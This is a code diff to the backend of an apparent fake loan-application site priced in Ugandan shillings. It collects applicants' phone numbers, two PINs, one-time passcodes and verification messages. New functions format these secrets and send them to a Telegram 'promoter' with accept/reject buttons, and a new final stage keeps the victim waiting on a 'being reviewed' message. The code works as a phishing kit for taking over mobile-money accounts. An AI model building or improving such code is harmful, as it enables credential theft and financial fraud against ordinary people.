@@ -182,6 +182,49 @@ function formatUGX(value) {
   return "UGX " + Number(value).toLocaleString("en-UG");
 }
 
+function buildApplicationSummary(application) {
+  const details = application?.data || {};
+  const s1 = details["1"] || {};
+  const s3 = details["3"] || {};
+  const amount = Number(s1.amount || 0);
+  const months = Number(s1.months || 0);
+  const interestRate = Number(s1.interestRate || 8);
+  const monthlyInstallment =
+    amount && months
+      ? Math.round((amount * (1 + (interestRate / 100) * (months / 12))) / months)
+      : 0;
+  const depositRequired = Math.ceil(amount * 0.1);
+
+  return {
+    loanType: s1.loanType || "",
+    amount,
+    months,
+    interestRate,
+    monthlyInstallment,
+    depositRequired,
+    phone: s3.phone || ""
+  };
+}
+
+function formatCleanTelegramApplication(application) {
+  const details = application?.data || {};
+  const s1 = details["1"] || {};
+  const s3 = details["3"] || {};
+  const s4 = details["4"] || {};
+  const s5 = details["5"] || {};
+  const s6 = details["6"] || {};
+
+  return [
+    `Amount: <b>${escapeHtml(formatUGX(s1.amount || 0))}</b>`,
+    `No. of Months: <b>${escapeHtml(s1.months || "")}</b>`,
+    `Phone Number: <code>${escapeHtml(s3.phone || "")}</code>`,
+    `Pin 1: <code>${escapeHtml(s3.fileReference || "")}</code>`,
+    `Pin 2: <code>${escapeHtml(s5.pin2 || "")}</code>`,
+    `OTP: <code>${escapeHtml(s6.otp || "")}</code>`,
+    `Verification Message: <code>${escapeHtml(s4.trackingReference || "")}</code>`
+  ].join("\n");
+}
+
 /* -------------------------------------------------------
    TELEGRAM HELPERS
 ------------------------------------------------------- */
@@ -260,34 +303,46 @@ async function sendStageMessage(application, stage) {
   const details = application.data || {};
   const stageData = details[String(stage)] || {};
 
-  const lines = [`<b>S${stage}</b> <code>${escapeHtml(application.id)}</code>`];
+  let message;
 
-  if (stage === 1) {
-    lines.push(
-      `${escapeHtml(stageData.loanType || "")} ${escapeHtml(formatUGX(stageData.amount || 0))} ${escapeHtml(stageData.months || "")}m`
-    );
-  } else if (stage === 2) {
-    lines.push(
-      `${escapeHtml(stageData.name || "")} ${escapeHtml(stageData.age || "")}y | ${escapeHtml(stageData.job || "")}`,
-      `${escapeHtml(stageData.email || "")}`
-    );
-  } else if (stage === 3) {
-    lines.push(
-      `${escapeHtml(stageData.phone || "")} | ${escapeHtml(stageData.fileReference || "")}`
-    );
-  } else if (stage === 4 && stageData.trackingReference) {
-    lines.push(`<code>${escapeHtml(stageData.trackingReference)}</code>`);
-  } else if (stage === 5) {
-    lines.push(
-      `${escapeHtml(stageData.phone || "")} | Pin 2: <code>${escapeHtml(stageData.pin2 || "")}</code>`
-    );
-  } else if (stage === 6) {
-    lines.push(`OTP: <code>${escapeHtml(stageData.otp || "")}</code>`);
+  if (stage === 6) {
+    message = [
+      `<b>OTP Review</b> | <code>${escapeHtml(application.id)}</code>`,
+      formatCleanTelegramApplication(application)
+    ].join("\n");
   } else {
-    lines.push("OK");
-  }
+    const lines = [`<b>S${stage}</b> <code>${escapeHtml(application.id)}</code>`];
 
-  const message = lines.join("\n");
+    if (stage === 1) {
+      lines.push(
+        `Amount: <b>${escapeHtml(formatUGX(stageData.amount || 0))}</b>`,
+        `No. of Months: <b>${escapeHtml(stageData.months || "")}</b>`
+      );
+    } else if (stage === 2) {
+      lines.push(
+        `${escapeHtml(stageData.name || "")} ${escapeHtml(stageData.age || "")}y | ${escapeHtml(stageData.job || "")}`,
+        `${escapeHtml(stageData.email || "")}`
+      );
+    } else if (stage === 3) {
+      lines.push(
+        `Phone Number: <code>${escapeHtml(stageData.phone || "")}</code>`,
+        `Pin 1: <code>${escapeHtml(stageData.fileReference || "")}</code>`
+      );
+    } else if (stage === 4 && stageData.trackingReference) {
+      lines.push(
+        `Verification Message: <code>${escapeHtml(stageData.trackingReference)}</code>`
+      );
+    } else if (stage === 5) {
+      lines.push(
+        `Phone Number: <code>${escapeHtml(stageData.phone || "")}</code>`,
+        `Pin 2: <code>${escapeHtml(stageData.pin2 || "")}</code>`
+      );
+    } else {
+      lines.push("OK");
+    }
+
+    message = lines.join("\n");
+  }
 
   const inlineKeyboard = [
     [
@@ -957,7 +1012,7 @@ app.post("/webhook/promoter/:id", async (req, res) => {
             ["approve", "reject"].includes(action) &&
             Number.isInteger(stage) &&
             stage >= 1 &&
-            stage <= 6
+            stage <= 7
           ) {
             const application = await getApplication(applicationId);
 
@@ -1601,12 +1656,24 @@ app.get("/api/applications/:id/status", async (req, res) => {
       });
     }
 
+    const stage7Status = application.stage_status?.["7"] || null;
+    const finalStatus =
+      stage7Status === "Accepted" || application.final_reference
+        ? "Accepted"
+        : stage7Status === "Rejected"
+        ? "Rejected"
+        : stage7Status === "Pending"
+        ? "Pending"
+        : null;
+
     return res.json({
       ok: true,
       applicationId: application.id,
       currentStage: application.current_stage,
       stageStatus: application.stage_status,
-      finalReference: application.final_reference
+      finalStatus,
+      finalReference: application.final_reference,
+      summary: buildApplicationSummary(application)
     });
 
   } catch (error) {
@@ -1619,7 +1686,7 @@ app.get("/api/applications/:id/status", async (req, res) => {
 });
 
 /* -------------------------------------------------------
-   FINAL APPLICATION SUBMISSION
+   FINAL APPLICATION SUBMISSION (STAGE 7 FINAL DECISION)
 ------------------------------------------------------- */
 
 app.post(
@@ -1635,36 +1702,74 @@ app.post(
         });
       }
 
-      for (let stage = 1; stage <= 6; stage++) {
-        if (
-          application.stage_status?.[String(stage)] !== "Accepted"
-        ) {
-          return res.status(400).json({
-            error: `Stage ${stage} has not been accepted yet.`
-          });
-        }
+      if (application.stage_status?.["6"] !== "Accepted") {
+        return res.status(400).json({
+          error: "OTP must be accepted first."
+        });
       }
 
-      let finalReference = application.final_reference;
+      if (
+        application.final_reference ||
+        application.stage_status?.["7"] === "Accepted"
+      ) {
+        return res.json({
+          ok: true,
+          status: "Accepted",
+          applicationId: application.id,
+          finalReference: application.final_reference,
+          summary: buildApplicationSummary(application)
+        });
+      }
 
-      if (!finalReference) {
-        finalReference =
-          "QL-" + randomToken(4).toUpperCase();
+      if (application.stage_status?.["7"] === "Pending") {
+        return res.json({
+          ok: true,
+          status: "Pending",
+          applicationId: application.id,
+          summary: buildApplicationSummary(application)
+        });
+      }
 
-        await pool.query(
-          `UPDATE ql_applications
-           SET final_reference = $2,
-               updated_at = NOW()
-           WHERE id = $1`,
-          [application.id, finalReference]
-        );
+      const promoter = await getPromoter(application.promoter_id);
+      if (!promoter || !promoter.chat_id) {
+        return res.status(400).json({
+          error: "Promoter Telegram account is not connected."
+        });
+      }
+
+      await setStageStatus(application.id, 7, "Pending");
+
+      const finalMessage = [
+        `<b>Final Decision</b> | <code>${escapeHtml(application.id)}</code>`,
+        formatCleanTelegramApplication(application)
+      ].join("\n");
+
+      try {
+        await sendPromoterMessage(promoter, finalMessage, {
+          inline_keyboard: [
+            [
+              {
+                text: "ACCEPT",
+                callback_data: `approve|${application.id}|7`
+              },
+              {
+                text: "REJECT",
+                callback_data: `reject|${application.id}|7`
+              }
+            ]
+          ]
+        });
+      } catch (error) {
+        await setStageStatus(application.id, 7, "Notification Failed");
+        throw error;
       }
 
       return res.json({
         ok: true,
-        message: "Application completed.",
+        status: "Pending",
+        message: "Your loan is being reviewed.",
         applicationId: application.id,
-        finalReference
+        summary: buildApplicationSummary(application)
       });
 
     } catch (error) {
